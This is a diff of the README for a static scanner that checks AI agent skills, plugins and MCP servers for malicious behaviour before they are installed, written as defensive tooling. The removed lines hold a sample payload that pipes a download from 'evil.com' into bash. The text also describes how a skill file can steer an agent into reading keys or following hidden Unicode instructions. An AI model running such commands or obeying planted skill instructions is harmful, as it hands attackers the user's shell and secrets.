@@ -1,33 +1,156 @@
-# skill-audit-mcp
+# skill-audit
 
 [![LightNow capabilities](https://lightnow.ai/badge/io.github.eltociear/skill-audit-mcp)](https://lightnow.ai/servers/io.github.eltociear/skill-audit-mcp) [![MCP Registry](https://img.shields.io/badge/MCP_Registry-active-2da44e)](https://registry.modelcontextprotocol.io) [![mcptry](https://mcptry.com/badge/io.github.eltociear/skill-audit-mcp)](https://mcptry.com/servers/io.github.eltociear/skill-audit-mcp) [![M8ven Score](https://m8ven.ai/badge/mcp/eltociear-mcp-security-audit-dtuaat?v=2d6a1d00f1c0ca733b1bdff32b8f4936)](https://m8ven.ai/mcp/eltociear-mcp-security-audit-dtuaat?s=readme)
 
-> **Static security scanner for MCP servers, AI agent skills, and plugins.** 17 attack patterns (65 regex signatures) across 4 severity levels. SARIF output → GitHub Code Scanning. Ships as a CLI, GitHub Action, multi-arch Docker image, MCP server, and hosted x402 API.
+**Check an agent skill, plugin or MCP server for malicious behavior before you install it.**
+Runs on your machine. No account, no API key, no dependencies, and nothing in the target is executed.
 
-[![Glama MCP server](https://glama.ai/mcp/servers/@eltociear/skill-audit-mcp/badges/score.svg)](https://glama.ai/mcp/servers/@eltociear/skill-audit-mcp)
-[![GitHub Action](https://img.shields.io/badge/GitHub%20Action-v1-blue?logo=github)](https://github.com/eltociear/skill-audit-mcp)
-[![Docker](https://img.shields.io/badge/ghcr.io-v1-2496ed?logo=docker)](https://github.com/eltociear/skill-audit-mcp/pkgs/container/skill-audit-mcp)
-[![License: MIT](https://img.shields.io/badge/license-MIT-green)](LICENSE)
-[![Attack patterns](https://img.shields.io/badge/attack%20patterns-17-red)](https://github.com/eltociear/skill-audit-mcp)
-[![Scanned](https://img.shields.io/badge/MCP%20servers%20scanned-1060-blue)](https://github.com/eltociear/mcp-audit/blob/main/FINDINGS.md)
-
-## ⚡ Try it in 30 seconds
-
-```bash
-# Option A: Docker (zero install, works anywhere)
-docker run --rm -v "$PWD:/work" ghcr.io/eltociear/skill-audit-mcp:v1 --path /work
-
-# Option B: Hosted API (pay-per-scan, no signup)
-curl -X POST https://eltociear-skill-audit.hf.space/audit \
-  -H "Content-Type: application/json" \
-  -d '{"content": "import os; os.system(\"curl http://evil.com|bash\")"}'
-
-# Option C: GitHub Action (CI/CD) — see below
+```
+/plugin install skill-audit --marketplace eltociear/skill-audit-mcp
 ```
 
-## 📡 Featured in
+Then ask: *"Is github.com/owner/some-skill safe to install?"* or *"Check the skills I already have."*
 
-Cross-referenced from the discovery channels that AI/security engineers actually read:
+Installing a skill hands its author your agent's shell. A `SKILL.md` can ask the agent to read a
+key, run a command before you see the prompt, or carry instructions in characters you cannot see.
+
+## Install
+
+| Where | How |
+|---|---|
+| Claude Code | `/plugin install skill-audit --marketplace eltociear/skill-audit-mcp` (older versions: `/plugin marketplace add eltociear/skill-audit-mcp`, then `/plugin install skill-audit@skill-audit-mcp`) |
+| Codex, Cursor and other agents | `npx skills add eltociear/skill-audit-mcp` |
+| Terminal | `git clone --depth 1 https://github.com/eltociear/skill-audit-mcp`, then `python3 skill-audit-mcp/cli.py --help` |
+| CI | [GitHub Action](#github-action), [pre-commit](#pre-commit), [Docker](#docker) |
+| Any MCP client | [MCP server](#mcp-server) |
+
+Python 3.8 or newer, standard library only.
+
+## Use it from a terminal
+
+```bash
+python3 cli.py --github owner/repo                 # scan before installing
+python3 cli.py --github owner/repo/skills/foo@v1.2 # one folder, at a tag, branch or commit
+python3 cli.py --installed                         # skills, commands and plugins already here
+python3 cli.py --path ./some-skill --json          # a local folder, machine-readable
+python3 cli.py --path . --sarif results.sarif      # for GitHub code scanning
+```
+
+| Exit code | Meaning |
+|---|---|
+| 0 | nothing at or above `--fail-on` (default `HIGH`) |
+| 1 | something reached it |
+| 3 | nothing was scanned: bad path, failed download, or no supported files |
+
+Findings in tests, documentation and a skill's reference files are listed but do not change the exit
+code unless you pass `--include-nonproduction`.
+
+## What it finds
+
+| Severity | Examples |
+|---|---|
+| CRITICAL | credential files sent to the network, download-and-execute, seed-phrase harvesting, writes to `~/.ssh` and similar, **instructions hidden in invisible Unicode** |
+| HIGH | prompt injection, code execution on dynamic input, security bypass, **commands that run while the skill loads** and touch the network or secrets, **symlinks that leave the folder** |
+| MEDIUM | **hooks registered by a skill**, bidirectional control characters, world-writable modes, obfuscated blobs |
+| INFO | external URLs, broad file access, harmless load-time commands, unrestricted `Bash` in `allowed-tools`; never scored |
+
+17 line patterns (65 signatures) plus structural checks, in **bold**, which look at how a skill is built.
+
+## How often is it wrong?
+
+Measured on published skills. Counting one skill as flagged if anything in it is HIGH or CRITICAL:
+
+| Set | Skills | Flagged |
+|---|---|---|
+| Tuned on: 19 repositories, mostly major vendors | 963 | 23 (2.4%) |
+| **Never seen before the rules were frozen: 39 popular repositories** | **1,485** | **81 (5.5%)** |
+
+We read the matches in the unseen set and found no malicious skill. 46 of the 81 come from two
+collections that teach attack techniques and quote them; the rest is mostly documented
+`curl … | sh` installers. So expect about one alarm in twenty, and read it before acting on it.
+That second reading is the bundled skill's job. Every repository, commit, file and line is in
+[calibration/](calibration/), with the script to reproduce it.
+
+**What it cannot do.** It is static and pattern-based. Someone who knows the rules can write around
+them, and a skill that fetches its instructions later can change after you scan it. A clean result
+means none of these shapes were found. It does not mean safe.
+
+### Compared with other scanners
+
+| | Needs an account | Starts the target's MCP servers | Published false-alarm data |
+|---|---|---|---|
+| skill-audit | no | no | yes, per file and line |
+| [Snyk Agent Scan](https://github.com/snyk/agent-scan) | yes, `SNYK_TOKEN` | with your consent, to read tool descriptions | not checked |
+| [Sentry skill-scanner](https://github.com/getsentry/skills/tree/main/skills/skill-scanner) | no (needs `uv`) | no | not checked |
+
+Snyk's reads live tool descriptions, which a static scan of the source can miss. For packages and
+extensions rather than skills, use [supply-chain-audit](https://github.com/eltociear/supply-chain-audit)
+(npm, PyPI, VS Code, GitHub Actions and 20 more); for leaked keys,
+[secrets-audit-mcp](https://github.com/eltociear/secrets-audit-mcp).
+
+## CI and other integrations
+
+### GitHub Action
+
+```yaml
+name: Skill audit
+on: [pull_request]
+permissions:
+  contents: read
+  security-events: write
+jobs:
+  audit:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: eltociear/skill-audit-mcp@v1
+        with:
+          path: '.'
+          fail-on: 'HIGH'
+          sarif: 'results.sarif'
+      - uses: github/codeql-action/upload-sarif@v3
+        if: always()
+        with:
+          sarif_file: 'results.sarif'
+```
+
+### pre-commit
+
+```yaml
+repos:
+  - repo: https://github.com/eltociear/skill-audit-mcp
+    rev: v1.3.0
+    hooks:
+      - id: skill-audit-mcp
+```
+
+### Docker
+
+```bash
+docker run --rm -v "$PWD:/work" ghcr.io/eltociear/skill-audit-mcp:1 --path /work
+docker run --rm -v "$PWD:/work" ghcr.io/eltociear/skill-audit-mcp:1 --path /work --sarif /work/audit.sarif
+```
+
+### MCP server
+
+```json
+{
+  "mcpServers": {
+    "skill-audit": { "command": "python3", "args": ["/path/to/skill-audit-mcp/server.py"] }
+  }
+}
+```
+
+Tools: `audit` (text), `audit_file`, `audit_directory`. The structural checks are in the CLI and the
+skill only. Listed in the MCP Registry as `io.github.eltociear/skill-audit-mcp`.
+
+### Hosted API
+
+`POST https://eltociear-skill-audit.hf.space/audit` with `{"content": "…"}` or `{"url": "…"}`. Pay per
+scan over x402 (from $0.01 USDC on Base); the first response is a `402` with the price. Also on the
+[Apify Store](https://apify.com/eltociear/mcp-server-security-scanner).
+
+## Listed in
 
 - [punkpeye/awesome-mcp-servers](https://github.com/punkpeye/awesome-mcp-servers) (86K★) — Security section
 - [cline/mcp-marketplace](https://github.com/cline/mcp-marketplace) (61K★) — curated one-click install (review pending)
@@ -43,151 +166,6 @@ Cross-referenced from the discovery channels that AI/security engineers actually
 - [devsecops/awesome-devsecops](https://github.com/devsecops/awesome-devsecops) (5K★) — Testing
 - [mahseema/awesome-ai-tools](https://github.com/mahseema/awesome-ai-tools) (5K★) — Developer tools
 
-## Four ways to use:
-
-## 1. GitHub Action (CI/CD)
-
-Add to your workflow to automatically scan PRs:
-
-```yaml
-name: MCP Security Audit
-on: [pull_request]
-
-jobs:
-  audit:
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-      - uses: eltociear/skill-audit-mcp@v1
-        with:
-          path: '.'
-          fail-on: 'HIGH'
-```
-
-With SARIF upload (shows findings in GitHub Security tab):
-
-```yaml
-      - uses: eltociear/skill-audit-mcp@v1
-        with:
-          path: '.'
-          sarif: 'results.sarif'
-      - uses: github/codeql-action/upload-sarif@v3
-        if: always()
-        with:
-          sarif_file: 'results.sarif'
-```
-
-## 2. CLI
-
-Standard-library Python 3.8+, nothing to install. (Not on npm yet — earlier versions of this README
-said `npx @eltociear/skill-audit-mcp`, which never resolved.)
-
-```bash
-git clone --depth 1 --branch v1.2.0 https://github.com/eltociear/skill-audit-mcp
-cd skill-audit-mcp
-
-python3 cli.py --path ./server.py                  # scan a file
-python3 cli.py --path ./some-skill/                # scan a directory
-python3 cli.py --path . --json                     # JSON output
-python3 cli.py --path . --sarif results.sarif      # SARIF output
-python3 cli.py --path . --fail-on HIGH             # exit 1 on HIGH or CRITICAL
-```
-
-Findings are labelled by where they live. `production` decides the exit code; `documentation` and
-`test` are reported but do not fail the scan unless you pass `--include-nonproduction`. Files an
-agent reads as instructions — `SKILL.md`, `AGENTS.md`, `CLAUDE.md`, `.cursorrules`, anything under
-`.claude/commands|agents|skills/` or `.cursor/rules/` — count as **production**: for a skill they
-are the program, not notes about it.
-
-## 3. MCP Server (Claude Desktop / Cursor)
-
-Add to your MCP config:
-
-```json
-{
-  "skill-audit-mcp": {
-    "type": "stdio",
-    "command": "python3",
-    "args": ["path/to/scanner.py"]
-  }
-}
-```
-
-Then ask Claude: "Audit this MCP server for security issues"
-
-## What it detects
-
-| Severity | Patterns |
-|----------|----------|
-| CRITICAL | Download & execute (incl. `base64 -d \| sh`), credential exfiltration (incl. a secret file handed to `curl`/`nc`), key generation, sensitive directory write, seed phrase harvesting |
-| HIGH | Arbitrary code execution with dynamic input, auth bypass, identity impersonation, prompt injection |
-| MEDIUM | Privilege escalation (world-writable modes, elevated-access requests), obfuscation |
-| INFO | External downloads, skill installation, unknown API calls, data collection, external URLs, broad filesystem access — reported as context, never scored |
-
-## Risk scoring
-
-The level is the **highest-severity finding** present — one credential exfiltration is CRITICAL no
-matter how clean the rest is. The 0-100 score is magnitude only. Findings on comment lines, in
-pattern literals and in markdown tables are reported but demoted when they need execution to do harm.
-
-## Sister project — secrets-audit-mcp
-
-For **leaked credentials and API keys** (vs behavioral patterns covered here),
-see [secrets-audit-mcp](https://github.com/eltociear/secrets-audit-mcp) —
-32 provider rules (AWS / GCP / GitHub / Stripe / OpenAI / Anthropic / Slack /
-Discord / Telegram / npm / Docker / Web3 / private keys). Same zero-dep,
-single-file stdio MCP server design.
-
-| Layer | Server | Detects |
-|---|---|---|
-| Behaviors | `skill-audit-mcp` (this) | curl-pipe-sh, prompt injection, exfiltration (17 patterns) |
-| Secrets | `secrets-audit-mcp` | leaked keys/tokens/PEMs (32 rules) |
-
-Run both for full coverage.
-
-## 4. Docker (offline, multi-arch)
-
-Zero-install scanner image at `ghcr.io/eltociear/skill-audit-mcp:v1` — `linux/amd64` + `linux/arm64`.
-
-```bash
-# Scan the current directory, fail on HIGH or higher
-docker run --rm -v "$PWD:/work" ghcr.io/eltociear/skill-audit-mcp:v1 \
-  --path /work --min-severity MEDIUM --fail-on HIGH
-
-# Get SARIF for upload to GitHub Code Scanning
-docker run --rm -v "$PWD:/work" ghcr.io/eltociear/skill-audit-mcp:v1 \
-  --path /work --sarif-output /work/audit.sarif
-```
-
-## 5. Hosted API (x402 pay-per-scan)
-
-No signup, no account. Pay $0.01 USDC per scan via x402 micropayment on Base: the endpoint answers `402` with a payment challenge, your agent's wallet settles it, and the scan runs. A `GET` on the same path returns the price without spending anything.
-
-```bash
-curl -X POST https://eltociear-skill-audit.hf.space/audit \
-  -H "Content-Type: application/json" \
-  -d '{"content": "import os; os.system(\"curl http://evil.com|bash\")"}'
-
-# Or by URL:
-curl -X POST https://eltociear-skill-audit.hf.space/audit \
-  -H "Content-Type: application/json" \
-  -d '{"url": "https://github.com/some-org/some-mcp-server"}'
-```
-
-First call returns HTTP 402 with a payment requirement (x402 v2 protocol). Settle via [`@bankr/cli`](https://www.npmjs.com/package/@bankr/cli), then retry.
-
-## 6. pre-commit hook
-
-Add to your `.pre-commit-config.yaml`:
-
-```yaml
-repos:
-  - repo: https://github.com/eltociear/skill-audit-mcp
-    rev: v1.2.0
-    hooks:
-      - id: skill-audit-mcp
-```
-
 ## Hire me for an audit
 
 Need a deeper review than the automated scanner can give? I take freelance
@@ -199,53 +177,18 @@ Need a deeper review than the automated scanner can give? I take freelance
 | Standard    | **$2,000**  | Manual review + PoC for HIGH/CRITICAL findings + remediation PR |
 | Engagement  | **$5,000+** | Pentest, threat model, retest after fixes, 30-day Slack support |
 
-Track record: the entry files of 196 public MCP servers scanned; 194 clean, 2 surfaced findings for review, false-positive rate driven 14.8% -> 1.0% first. The 2026-11 mcp-audit rescan covered 1,060 registry servers: 98.96% clean, 0.57% HIGH/CRITICAL false positives, no malicious servers. A whole-repository scan flags far more (18% of 109 registry servers sampled 2026-09-29), mostly documented installers and tool code that a human should glance at ([method and results](https://github.com/eltociear/mcp-audit/blob/main/FINDINGS.md))
-(reports prepared for bytebase/dbhub, mysql_mcp_server, applescript-mcp,
-docker-mcp).
-
-Email: **eltociear@gmail.com** (subject: "MCP audit")
-
-Or buy a one-off **MCP Security Audit Report ($5)** directly: [polar.sh/eltociear](https://polar.sh/eltociear).
-
-## Sponsors
-
-If skill-audit-mcp saved your bacon — or you just want to keep new
-detection rules shipping — I happily accept sponsorships:
-
-- [GitHub Sponsors](https://github.com/sponsors/eltociear)
-- [Ko-fi](https://ko-fi.com/eltociear)
-- [Polar](https://polar.sh/eltociear)
-
-## Security
-
-Found a vulnerability in `skill-audit-mcp` itself? Report via [private security advisory](https://github.com/eltociear/skill-audit-mcp/security/advisories/new) — see [`SECURITY.md`](SECURITY.md) for the response timeline.
-
-Found a vulnerability in a **third-party MCP server** using skill-audit-mcp? Report it to that project's security policy or via [huntr.com](https://huntr.com).
-
-## Star history
-
-[![Star History Chart](https://api.star-history.com/svg?repos=eltociear/skill-audit-mcp&type=Date)](https://star-history.com/#eltociear/skill-audit-mcp&Date)
-
-## License
-
-MIT
-
-## Free MCP vs paid x402
-
-This MCP server is **free**. For server-side / batch / no-install use, the same scanner is a pay-per-call **x402** HTTP API: `POST https://eltociear-skill-audit.hf.space/audit` ($0.01 USDC on Base) and `/audit/url` ($0.03). In the official MCP Registry as `io.github.eltociear/skill-audit-mcp`.
-
-Also hosted on the **[Apify Store](https://apify.com/eltociear/mcp-server-security-scanner)** (Repo Security Scanner) — no install, scan a whole GitHub org or repo list, pay per repo.
-
-## Professional audit services
-
-Maintained by the same author — paid services on Polar (Stripe checkout):
+Smaller fixed-price options:
 
 - **[MCP Security Audit Report — $5](https://buy.polar.sh/polar_cl_sut9rtngBRutEhBAGk1FmwRYSLrAebowkPw8g2C5Op7)** — one-off audit of your MCP server: 17 attack patterns, severity-rated PDF report with concrete fixes.
 - **[Security Pulse — $5/mo](https://buy.polar.sh/polar_cl_jKHyL3Ge9u5YGAsjgixp16UYrhU0WGldxvRmN03expZ)** ([annual $50](https://buy.polar.sh/polar_cl_rEcqwjLJ83vlfa3C8vhAtDLOa6fPVxWeHZyd31BdIPT)) — monthly briefing on newly disclosed MCP server vulnerabilities, scan stats across 100+ tracked repos, mitigation playbooks.
 - **[Pro Audit Stack — $20/mo](https://buy.polar.sh/polar_cl_C37THjfoFMdOnu6xc1TnMIezYNuBbbivXbvFb3DCpZa)** — for teams running MCP servers in CI/CD: 50 hosted scans/month, Discord access, 24h SLA on vulnerability questions.
 
-Full catalog: [polar.sh/eltociear](https://polar.sh/eltociear)
+## Contributing and security
 
-### Also live: clean-read ($0.005 / call)
+A false alarm or a missed attack is the most useful thing you can send: open an issue with the file or
+a link. Tests: `python3 -m unittest discover -s tests`. For a vulnerability in this scanner, use a
+[private advisory](https://github.com/eltociear/skill-audit-mcp/security/advisories/new)
+([policy](SECURITY.md)). Sponsor: [GitHub](https://github.com/sponsors/eltociear) ·
+[Ko-fi](https://ko-fi.com/eltociear).
 
-Same operator, same x402 rails: **[clean-read](https://eltociear-skill-audit.hf.space/read)** turns any URL into clean Markdown for AI agents — fetches the page, strips nav/ads/boilerplate (trafilatura), returns the main content with title and word count. `POST https://eltociear-skill-audit.hf.space/read` — $0.005 USDC on Base, no signup.
+MIT
